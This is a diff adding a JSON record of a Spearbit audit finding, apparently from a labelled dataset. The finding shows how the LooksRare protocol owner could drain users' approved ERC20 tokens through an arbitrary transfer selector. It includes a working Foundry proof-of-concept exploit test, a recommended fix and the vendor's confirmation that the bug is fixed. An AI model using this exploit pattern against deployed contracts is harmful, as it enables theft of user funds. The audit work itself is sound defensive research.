@@ -1,0 +1,109 @@
+{
+  "assignment": {
+    "category": "access_control",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "access_control.admin_privilege_abuse"
+    ],
+    "subcategory": "admin_privilege_abuse"
+  },
+  "finding": {
+    "auditfirm_id": "6",
+    "auditfirms_auditfirm": {
+      "logo_square": "spearbit_square.png",
+      "name": "Spearbit"
+    },
+    "bookmarked": false,
+    "content": "## Severity: Critical Risk\n\n## Context:\n- LooksRareProtocol.sol#L138\n- LooksRareProtocol.sol#L391-L398\n- ITransferSelectorNFT.sol#L14-L17\n- TransferSelectorNFT.sol#L41\n- TransferSelectorNFT.sol#L89-L98\n\n## Description:\nThe Protocol owner can drain users' currency tokens that have been approved to the protocol. Makers who want to bid on NFTs would need to approve their currency token to be spent by the protocol. The owner should not be able to access these funds for free.\n\nThe owner can drain the funds as follows:\n\n1. Calls `addTransferManagerForAssetType` and assigns the currency token as the `transferManagerForAssetType` and `IERC20.transferFrom.selector` as the `selectorForAssetType` for a new `assetType`.\n2. Signs an almost empty `MakerAsk` order and sets its collection as the address of the targeted user and the `assetType` to the newly created `assetType`. The owner also creates the corresponding `TakerBid` by setting the `recipient` field to the amount of currency they would like to transfer.\n3. Calls the `executeTakerBid` endpoint with the above data without a `merkleTree` or `affiliate`.\n\n```solidity\n// file: test/foundry/Attack.t.sol\npragma solidity 0.8.17;\n\nimport {IStrategyManager} from \"../../contracts/interfaces/IStrategyManager.sol\";\nimport {IBaseStrategy} from \"../../contracts/interfaces/IBaseStrategy.sol\";\nimport {OrderStructs} from \"../../contracts/libraries/OrderStructs.sol\";\nimport {ProtocolBase} from \"./ProtocolBase.t.sol\";\nimport {MockERC20} from \"../mock/MockERC20.sol\";\n\ncontract NullStrategy is IBaseStrategy {\n    function isLooksRareV2Strategy() external pure override returns (bool) {\n        return true;\n    }\n\n    function executeNull(\n        OrderStructs.TakerBid calldata /* takerBid */,\n        OrderStructs.MakerAsk calldata /* makerAsk */\n    )\n        external\n        pure\n        returns (\n            uint256 price,\n            uint256[] memory itemIds,\n            uint256[] memory amounts,\n            bool isNonceInvalidated\n        )\n    {}\n}\n\ncontract AttackTest is ProtocolBase {\n    NullStrategy private nullStrategy;\n    MockERC20 private mockERC20;\n    uint256 private signingOwnerPK = 42;\n    address private signingOwner = vm.addr(signingOwnerPK);\n    address private victimUser = address(505);\n\n    function setUp() public override {\n        super.setUp();\n        vm.startPrank(_owner);\n        looksRareProtocol.initiateOwnershipTransfer(signingOwner);\n        // This particular strategy is not a requirement of the exploit.\n        nullStrategy = new NullStrategy();\n        looksRareProtocol.addStrategy(\n            0,\n            0,\n            0,\n            NullStrategy.executeNull.selector,\n            false,\n            address(nullStrategy)\n        );\n        mockERC20 = new MockERC20();\n        looksRareProtocol.updateCurrencyWhitelistStatus(address(mockERC20), true);\n        looksRareProtocol.updateCreatorFeeManager(address(0));\n        mockERC20.mint(victimUser, 1000);\n        vm.stopPrank();\n        vm.prank(signingOwner);\n        looksRareProtocol.confirmOwnershipTransfer();\n    }\n\n    function testDrain() public {\n        vm.prank(victimUser);\n        mockERC20.approve(address(looksRareProtocol), 1000);\n        vm.startPrank(signingOwner);\n        looksRareProtocol.addTransferManagerForAssetType(\n            2,\n            address(mockERC20),\n            mockERC20.transferFrom.selector\n        );\n        OrderStructs.MakerAsk memory makerAsk =\n            _createSingleItemMakerAskOrder({\n                askNonce: 0,\n                subsetNonce: 0,\n                strategyId: 1, // null strategy\n                assetType: 2, // ERC20 asset!\n                orderNonce: 0,\n                collection: victimUser, // <--- will be used as the `from`\n                currency: address(0),\n                signer: signingOwner,\n                minPrice: 0,\n                itemId: 1\n            });\n        bytes memory signature = _signMakerAsk(makerAsk, signingOwnerPK);\n        OrderStructs.TakerBid memory takerBid = OrderStructs.TakerBid(\n            address(1000), // `amount` field for the `transferFrom`\n            0,\n            makerAsk.itemIds,\n            makerAsk.amounts,\n            bytes(\"\")\n        );\n        looksRareProtocol.executeTakerBid(\n            takerBid,\n            makerAsk,\n            signature,\n            _EMPTY_MERKLE_TREE,\n            _EMPTY_AFFILIATE\n        );\n        vm.stopPrank();\n        assertEq(mockERC20.balanceOf(signingOwner), 1000);\n        assertEq(mockERC20.balanceOf(victimUser), 0);\n    }\n}\n```\n\n## Recommendation:\nIt would be best to fix the selector instead of the protocol owner being able to assign arbitrary selectors for `managerSelectorOfAssetType[assetType]`. This can be done by requiring all selected transfer managers to adhere to the same interface which defines the following endpoint:\n\n```solidity\ninterface ITransferManager {\n    ...\n    function executeTransfer(\n        address collection,\n        address from,\n        address to,\n        uint256[] calldata itemIds,\n        uint256[] calldata amounts\n    )\n}\n```\n\nThe endpoint name `executeTransfer` above should be chosen to avoid selector collision with potential currencies that will be allowed for the protocol (IERC20 tokens or even all the endpoint selectors involved in the protocol).\n\nThe call in `transferNFT` can be changed to:\n\n```solidity\n(bool status, ) = ITransferManager(transferManager).executeTransfer(\n    collection,\n    sender,\n    recipient,\n    itemIds,\n    amounts\n);\n```\n\nAnd `managerSelectorOfAssetType`'s type can be changed to:\n\n```solidity\nmapping(uint256 => address) public managerSelectorOfAssetType;\n```\n\nThe above change also has the benefit of reducing gas costs.\n\n## LooksRare:\nThe ability to add new transfer managers and selectors for new asset types has been removed. Also, the transfer manager for ERC721 and ERC1155 assets gets assigned to an immutable variable upon deployment. Fixed in PR 308 and PR 363.\n\n## Spearbit:\nVerified",
+    "contest_id": "",
+    "contest_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/LooksRare-Spearbit-Security-Review.pdf",
+    "contest_prize_txt": "",
+    "finders_count": 4,
+    "firm_logo_square": "spearbit_square.png",
+    "firm_name": "Spearbit",
+    "general_score": 4,
+    "github_link": "",
+    "id": "6969",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "Saw-Mon and Natalie"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Riley Holterhus"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Optimum"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Maxime Viard"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Admin"
+        }
+      }
+    ],
+    "kind": "PDF",
+    "pdf_link": "https://solodit-bucket.s3.amazonaws.com/storage/reports/spearbit/LooksRare-Spearbit-Security-Review.pdf",
+    "pdf_page_from": 6,
+    "protocol_id": "6",
+    "protocol_name": "LOOKSRARE",
+    "protocols_protocol": {
+      "name": "LOOKSRARE",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Synthetics"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "NFT Marketplace"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "the-protocol-owner-can-drain-users-currency-tokens-spearbit-looksrare-pdf",
+    "source_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/LooksRare-Spearbit-Security-Review.pdf",
+    "sponsor_link": "",
+    "sponsor_name": "",
+    "summary": "\nThis bug report is about a critical risk in the LooksRareProtocol.sol, ITransferSelectorNFT.sol, and TransferSelectorNFT.sol. The Protocol owner can drain users' currency tokens that have been approved to the protocol. The owner can do this by calling addTransferManagerForAssetType and assigning the currency token as the transferManagerForAssetType and IERC20.transferFrom.selector as the selectorForAssetType for a new assetType. Then the owner creates an almost empty MakerAsk order and sets its collection as the address of the targeted user and the assetType to the newly created assetType. Finally, the owner calls the executeTakerBid endpoint with the above data without a merkleTree or affiliate.\n\nThe recommendation is to fix the selector instead of the protocol owner being able to assign arbitrary selectors for managerSelectorOfAssetType[assetType]. This can be done by requiring all selected transfer managers to adhere to the same interface which defines the executeTransfer endpoint. The call in_transferNFT can be changed to use the executeTransfer endpoint and the managerSelectorOfAssetType's type can be changed to mapping(uint256 => address). This change also has the benefit of reducing gas costs.\n\nThe bug has been fixed in PR 308 and PR 363 and has been verified by Spearbit.",
+    "title": "The Protocol owner can drain users' currency tokens"
+  }
+}
